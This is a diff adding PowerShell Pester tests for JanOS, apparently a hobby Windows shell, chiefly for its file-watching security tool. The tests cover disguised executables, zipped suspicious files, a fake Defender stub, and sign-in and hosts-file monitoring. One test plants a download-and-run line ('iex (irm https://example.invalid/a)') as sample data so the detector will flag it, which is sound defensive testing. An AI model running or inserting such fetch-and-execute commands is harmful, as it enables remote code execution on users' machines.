@@ -191,6 +191,24 @@ Describe 'page watch' {
     }
 }
 
+Describe 'notices for Notification Center' {
+    It 'keeps each notice as one line, tabs and line breaks removed, and only the last 40 of many' {
+        $file = Join-Path $UserDir 'notices.txt'
+        Remove-Item -LiteralPath $file -ErrorAction SilentlyContinue
+        Add-JanOSNotice 'JanOS Protect: be careful' "a`tb`r`nc"
+        $line = @(Get-Content -LiteralPath $file)[0]
+        ($line -split "`t").Count | Should -Be 5
+        ($line -split "`t")[1] | Should -Be 'JanOS Protect'
+        ($line -split "`t")[3] | Should -Be 'a b  c'
+        ($line -split "`t")[4] | Should -Be 'settings:privacy'
+        1..61 | ForEach-Object { Add-JanOSNotice 'Windows updates installed' "$_" }
+        $all = @(Get-Content -LiteralPath $file)
+        $all.Count | Should -BeLessOrEqual 60
+        ($all[-1] -split "`t")[3] | Should -Be '61'
+        ($all[-1] -split "`t")[1] | Should -Be 'Windows Update'
+    }
+}
+
 Describe 'privacy report' {
     It 'reads the times Windows notes and skips empty ones' {
         $t = Get-Date '2026-12-01 10:00'
@@ -206,7 +224,7 @@ Describe 'native shield' {
         $w = Join-Path $Temp 'watched'
         $pd = Join-Path $Temp 'protect'
         New-Item -ItemType Directory -Force $w, $pd | Out-Null
-        & (Get-CSharpCompiler) /nologo /target:winexe "/out:$exe" /reference:Microsoft.VisualBasic.dll (Join-Path $Root 'src\JanOSProtect.cs') | Out-Null
+        & (Get-CSharpCompiler) /nologo /target:winexe "/out:$exe" /reference:Microsoft.VisualBasic.dll /reference:System.IO.Compression.dll (Join-Path $Root 'src\JanOSProtect.cs') | Out-Null
         $LASTEXITCODE | Should -Be 0
         $p = Start-Process $exe -ArgumentList ('"{0}"' -f $pd), ('"{0}"' -f (Join-Path $Root 'rules\protect-rules.json')), '-watch', ('"{0}"' -f $w) -PassThru
         $logFile = Join-Path $pd 'protect.log'
@@ -231,6 +249,88 @@ Describe 'native shield' {
             $log | Should -Match 'BLOCKED JanOS.Protect.TestFile'
             $log | Should -Match 'SUSPICIOUS .*invoice.pdf.exe'
         } finally { Stop-Process -Id $p.Id -Force -ErrorAction SilentlyContinue }
+    }
+
+    It 'sees what a file really is, listens to Defender, and leaves an allowed file alone' {
+        if (-not (Get-CSharpCompiler)) { Set-ItResult -Skipped -Because 'no C# compiler of .NET Framework 4'; return }
+        $exe = Join-Path $Temp 'JanOSProtect2.exe'
+        $d = Join-Path $Temp 'look'
+        $pd = Join-Path $Temp 'protect2'
+        New-Item -ItemType Directory -Force $d, $pd | Out-Null
+        & (Get-CSharpCompiler) /nologo /target:winexe "/out:$exe" /reference:Microsoft.VisualBasic.dll /reference:System.IO.Compression.dll (Join-Path $Root 'src\JanOSProtect.cs') | Out-Null
+        # stands in for Microsoft Defender's scanner: it dislikes files with "bad" in their name
+        $def = Join-Path $Temp 'defender.cmd'
+        Set-Content $def "@echo off`r`necho %* | %SystemRoot%\System32\find.exe `"bad`" >nul`r`nif errorlevel 1 exit /b 0`r`necho Threat                  : Test:Win32/Pretend`r`nexit /b 2" -Encoding ASCII
+        function Look($name, $def = 'none') {
+            $i = New-Object Diagnostics.ProcessStartInfo $exe, ('"{0}" "{1}" -defender "{2}" -check "{3}"' -f $pd, (Join-Path $Root 'rules\protect-rules.json'), $def, (Join-Path $d $name))
+            $i.UseShellExecute = $false; $i.CreateNoWindow = $true; $i.RedirectStandardOutput = $true
+            $p = [Diagnostics.Process]::Start($i); $o = $p.StandardOutput.ReadToEnd(); $p.WaitForExit(); $o.Trim()
+        }
+        Copy-Item $exe (Join-Path $d 'letter.pdf')
+        Set-Content (Join-Path $d 'plain.pdf') 'MZ is not enough to be a program'
+        Look 'letter.pdf' | Should -Match '^suspicious\tit is a program'
+        Look 'plain.pdf' | Should -Match '^clean'
+        Add-Type -AssemblyName System.IO.Compression.FileSystem
+        New-Item -ItemType Directory (Join-Path $Temp 'zipped') | Out-Null
+        Set-Content (Join-Path $Temp 'zipped\invoice.pdf.exe') 'x'
+        [IO.Compression.ZipFile]::CreateFromDirectory((Join-Path $Temp 'zipped'), (Join-Path $d 'papers.zip'))
+        Look 'papers.zip' | Should -Match '^suspicious\t.*invoice.pdf.exe'
+        # a script from the internet that runs more from the internet; the same one written here is the user's own
+        $line = 'ie' + 'x (ir' + 'm https://example.invalid/a)'
+        Set-Content (Join-Path $d 'mine.ps1') $line
+        Set-Content (Join-Path $d 'got.ps1') $line
+        Set-Content (Join-Path $d 'got.ps1') "[ZoneTransfer]`r`nZoneId=3" -Stream Zone.Identifier
+        Look 'mine.ps1' | Should -Match '^clean'
+        Look 'got.ps1' | Should -Match '^suspicious\ta script that runs something straight from the internet'
+        Set-Content (Join-Path $d 'bad.exe') 'z'
+        Set-Content (Join-Path $d 'good.exe') 'y'
+        Look 'good.exe' $def | Should -Match '^clean'
+        Look 'bad.exe' $def | Should -Match '^malware\tTest:Win32/Pretend, Microsoft Defender'
+        Set-Content (Join-Path $pd 'allowed.txt') ((Get-FileHash (Join-Path $d 'bad.exe')).Hash + ' bad.exe')
+        Look 'bad.exe' $def | Should -Match '^allowed'
+        Look 'nothing.exe' | Should -Match '^missing'
+    }
+
+    It 'hears at once about a new sign-in program and a changed hosts file' {
+        if (-not (Get-CSharpCompiler)) { Set-ItResult -Skipped -Because 'no C# compiler of .NET Framework 4'; return }
+        $exe = Join-Path $Temp 'JanOSProtect3.exe'
+        $w = Join-Path $Temp 'watched3'
+        $pd = Join-Path $Temp 'protect3'
+        $hosts = Join-Path $Temp 'hosts-test'
+        $key = 'Software\JanOSProtectTest' + $PID
+        New-Item -ItemType Directory -Force $w, $pd | Out-Null
+        Set-Content $hosts '127.0.0.1 localhost'
+        New-Item "HKCU:\$key" -Force | Out-Null
+        Set-ItemProperty "HKCU:\$key" 'Known' '"C:\Apps\Known 1.2\known.exe" /quiet'
+        & (Get-CSharpCompiler) /nologo /target:winexe "/out:$exe" /reference:Microsoft.VisualBasic.dll /reference:System.IO.Compression.dll (Join-Path $Root 'src\JanOSProtect.cs') | Out-Null
+        $logFile = Join-Path $pd 'protect.log'
+        $p = Start-Process $exe -ArgumentList ('"{0}"' -f $pd), ('"{0}"' -f (Join-Path $Root 'rules\protect-rules.json')), '-watch', ('"{0}"' -f $w), '-signin', $key, '-hosts', ('"{0}"' -f $hosts) -PassThru
+        try {
+            $sw = [Diagnostics.Stopwatch]::StartNew()
+            while (-not ([string](Get-Content $logFile -Raw -ErrorAction SilentlyContinue) -match 'watch started') -and $sw.Elapsed.TotalSeconds -lt 30) { Start-Sleep -Milliseconds 100 }
+            Start-Sleep -Milliseconds 500
+            Set-ItemProperty "HKCU:\$key" 'Known' '"C:\Apps\Known 1.3\known.exe" /quiet'
+            Set-ItemProperty "HKCU:\$key" 'Stranger' 'C:\Apps\stranger.exe'
+            Set-Content $hosts "127.0.0.1 localhost`r`n10.0.0.9 www.example.com`r`n127.0.0.1 my.test"
+            $sw.Restart()
+            $log = ''
+            while ($sw.Elapsed.TotalSeconds -lt 30) {
+                $log = [string](Get-Content $logFile -Raw -ErrorAction SilentlyContinue)
+                if ($log -match 'Stranger' -and $log -match 'hosts file changed') { break }
+                Start-Sleep -Milliseconds 200
+            }
+            $log | Should -Match "new sign-in program 'Stranger'"
+            $log | Should -Not -Match "new sign-in program 'Known'"
+            $log | Should -Match 'hosts file changed : www.example.com > 10.0.0.9'
+            $log | Should -Not -Match 'my.test'
+            # asleep between events
+            $p.Refresh(); $cpu = $p.TotalProcessorTime.TotalMilliseconds
+            Start-Sleep 2
+            $p.Refresh(); $p.TotalProcessorTime.TotalMilliseconds - $cpu | Should -BeLessThan 40
+        } finally {
+            Stop-Process -Id $p.Id -Force -ErrorAction SilentlyContinue
+            Remove-Item "HKCU:\$key" -Recurse -Force -ErrorAction SilentlyContinue
+        }
     }
 }
 
@@ -287,6 +387,30 @@ Describe 'JanOS Desktop' {
             $p.WaitForExit(5000) | Should -BeTrue
             $p.ExitCode | Should -Be 0
         } finally { if (-not $p.HasExited) { Stop-Process -Id $p.Id -Force -ErrorAction SilentlyContinue } }
+    }
+
+    It 'copies, duplicates, renames and moves files (Files)' {
+        $exe = Join-Path $Temp 'JanOSDesktop.exe'
+        if (-not (Test-Path -LiteralPath $exe)) { Set-ItResult -Skipped -Because 'JanOS Desktop was not built'; return }
+        $work = [Reflection.Assembly]::Load([IO.File]::ReadAllBytes($exe)).GetType('FileWork')
+        [string]$dir = Join-Path $Temp 'files'
+        [string]$from = Join-Path $dir 'from'
+        [string]$to = Join-Path $dir 'to'
+        New-Item -ItemType Directory -Force $from, $to | Out-Null
+        [string]$file = Join-Path $from 'a note.txt'
+        Set-Content -LiteralPath $file -Value 'hello'
+        $list = [string[]]@($file)
+        $wait = { param($Done) for ($i = 0; $i -lt 100 -and -not (& $Done); $i++) { Start-Sleep -Milliseconds 100 }; & $Done }
+        $work.GetMethod('CopyTo').Invoke($null, @([IntPtr]::Zero, $list, $to, $null))
+        & $wait { Test-Path -LiteralPath (Join-Path $to 'a note.txt') } | Should -BeTrue -Because 'copied'
+        Get-Content -LiteralPath (Join-Path $to 'a note.txt') | Should -Be 'hello'
+        # into its own folder: a second file with a new name, the first one as it was
+        $work.GetMethod('CopyTo').Invoke($null, @([IntPtr]::Zero, $list, $from, $null))
+        & $wait { @(Get-ChildItem -LiteralPath $from).Count -eq 2 } | Should -BeTrue -Because 'duplicated'
+        $work.GetMethod('NameIt').Invoke($null, @([IntPtr]::Zero, $file, 'b.txt', $null))
+        & $wait { (Test-Path -LiteralPath (Join-Path $from 'b.txt')) -and -not (Test-Path -LiteralPath $file) } | Should -BeTrue -Because 'renamed'
+        $work.GetMethod('MoveTo').Invoke($null, @([IntPtr]::Zero, [string[]]@(Join-Path $from 'b.txt'), $to, $null))
+        & $wait { (Test-Path -LiteralPath (Join-Path $to 'b.txt')) -and -not (Test-Path -LiteralPath (Join-Path $from 'b.txt')) } | Should -BeTrue -Because 'moved'
     }
 
     It 'keeps its settings in desktop.txt' {
